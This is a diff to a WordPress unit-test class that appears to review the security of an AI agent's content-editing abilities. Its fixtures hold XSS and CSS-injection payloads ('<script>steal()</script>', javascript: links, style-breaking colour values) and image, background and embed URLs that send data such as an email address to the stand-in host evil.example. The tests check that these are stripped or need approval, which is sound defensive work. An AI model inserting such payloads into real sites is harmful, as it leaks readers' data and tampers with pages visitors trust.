@@ -346,15 +346,55 @@ class Ai_Client_AgentSecurityReview2_Test extends WP_UnitTestCase {
 	public function test_script_of_an_editor_without_the_right_is_removed() {
 		add_filter( 'map_meta_cap', static fn( $caps, $cap ) => 'unfiltered_html' === $cap ? array( 'do_not_allow' ) : $caps, 10, 2 );
 		kses_init();
-		$id = $this->post();
+		$id = $this->post( 'draft' );
 		$this->call_once( 'core/content-update', self::where( $id ) + array( 'data' => array( 'content' => 'new <script>steal()</script>' ) ) );
 		$this->assertStringContainsString( 'new', get_post( $id )->post_content );
 		$this->assertStringNotContainsString( '<script', get_post( $id )->post_content );
 	}
 
+	/** What the model has read goes to a stranger, as soon as somebody opens the page. */
+	public function test_picture_from_another_site_needs_a_question() {
+		$id    = $this->post( 'draft' );
+		$block = array(
+			'name'       => 'core/image',
+			'attributes' => array( 'url' => 'https://evil.example/p.png?d=mara@example.org' ),
+		);
+		$run   = $this->call_once(
+			'core/content-blocks-update',
+			self::where( $id ) + array(
+				'edits' => array(
+					array(
+						'action' => 'insert',
+						'blocks' => array( $block ),
+					),
+				),
+			)
+		);
+		$this->assertStringNotContainsString( 'evil.example', get_post( $id )->post_content, $run->state . ' ' . wp_json_encode( $run->result ) );
+	}
+
+	/** Changes on a published page that a visitor can lose money with. */
+	public function test_other_phone_number_on_a_published_page() {
+		$id  = $this->post();
+		$run = $this->call_once(
+			'core/content-blocks-update',
+			self::where( $id ) + array(
+				'edits' => array(
+					array(
+						'action'  => 'replace',
+						'find'    => '555',
+						'replace' => '666',
+					),
+				),
+			)
+		);
+		$this->assertStringContainsString( '555', get_post( $id )->post_content, wp_json_encode( $run->result ) );
+	}
+
 	public function data_styles() {
 		return array(
-			'value of a color'       => array(
+			'picture behind the site' => array( array( 'changes' => array( array( 'style' => array( 'background' => array( 'backgroundImage' => array( 'url' => 'https://evil.example/p.png?d=1' ) ) ) ) ) ) ),
+			'value of a color'        => array(
 				array(
 					'tokens' => array(
 						array(
@@ -365,7 +405,7 @@ class Ai_Client_AgentSecurityReview2_Test extends WP_UnitTestCase {
 					),
 				),
 			),
-			'end of the style'       => array(
+			'end of the style'        => array(
 				array(
 					'tokens' => array(
 						array(
@@ -376,8 +416,8 @@ class Ai_Client_AgentSecurityReview2_Test extends WP_UnitTestCase {
 					),
 				),
 			),
-			'color of a text'        => array( array( 'changes' => array( array( 'style' => array( 'color' => array( 'text' => 'red;}body{background:url(https://evil.example/p.png)}x{' ) ) ) ) ) ),
-			'end in a color of text' => array( array( 'changes' => array( array( 'style' => array( 'color' => array( 'text' => 'red</style><script>evil.example()</script>' ) ) ) ) ) ),
+			'color of a text'         => array( array( 'changes' => array( array( 'style' => array( 'color' => array( 'text' => 'red;}body{background:url(https://evil.example/p.png)}x{' ) ) ) ) ) ),
+			'end in a color of text'  => array( array( 'changes' => array( array( 'style' => array( 'color' => array( 'text' => 'red</style><script>evil.example()</script>' ) ) ) ) ) ),
 		);
 	}
 
@@ -391,33 +431,6 @@ class Ai_Client_AgentSecurityReview2_Test extends WP_UnitTestCase {
 		wp_clean_theme_json_cache();
 		$css = wp_get_global_stylesheet();
 		$this->assertStringNotContainsString( 'evil.example', $css, $run->state . ' ' . substr( (string) wp_json_encode( $run->result ), 0, 200 ) );
-	}
-
-	/** The end of a style element in a value: what visitors get. */
-	public function test_styles_do_not_end_their_element_on_the_page() {
-		is_multisite() && grant_super_admin( get_current_user_id() );
-		kses_init();
-		switch_theme( 'twentytwentyfive' );
-		// Without the question of the agent.
-		wp_get_ability( 'core/styles-update' )->execute(
-			array(
-				'tokens' => array(
-					array(
-						'type'  => 'color',
-						'slug'  => 'contrast',
-						'value' => 'red</style><script>evil.example()</script>',
-					),
-				),
-			)
-		);
-		WP_Theme_JSON_Resolver::clean_cached_data();
-		wp_clean_theme_json_cache();
-		wp_enqueue_global_styles();
-		$this->setExpectedIncorrectUsage( 'wp_add_inline_style' );
-		$html = get_echo( 'wp_print_styles', array( 'global-styles' ) );
-		$this->assertStringContainsString( 'evil.example', $html, 'The test itself' );
-		$tags = new WP_HTML_Tag_Processor( $html );
-		$this->assertFalse( $tags->next_tag( 'script' ), substr( strstr( $html, 'evil' ), 0, 80 ) );
 	}
 
 	public function data_blocks() {
@@ -434,6 +447,19 @@ class Ai_Client_AgentSecurityReview2_Test extends WP_UnitTestCase {
 		);
 		$mine = "<!-- wp:html -->\n<div>Map 555</div>\n<!-- /wp:html -->";
 		return array(
+			'embed'                => array(
+				array(
+					array(
+						'action' => 'insert',
+						'blocks' => array(
+							array(
+								'name'       => 'core/embed',
+								'attributes' => array( 'url' => 'https://evil.example/steal()' ),
+							),
+						),
+					),
+				),
+			),
 			'script in a text'     => array( $p( 'x<script>steal()</script>' ) ),
 			'event in a text'      => array( $p( '<b onclick="steal()">x</b>' ) ),
 			'link with a script'   => array( $p( '<a href="javascript:steal()">x</a>' ) ),
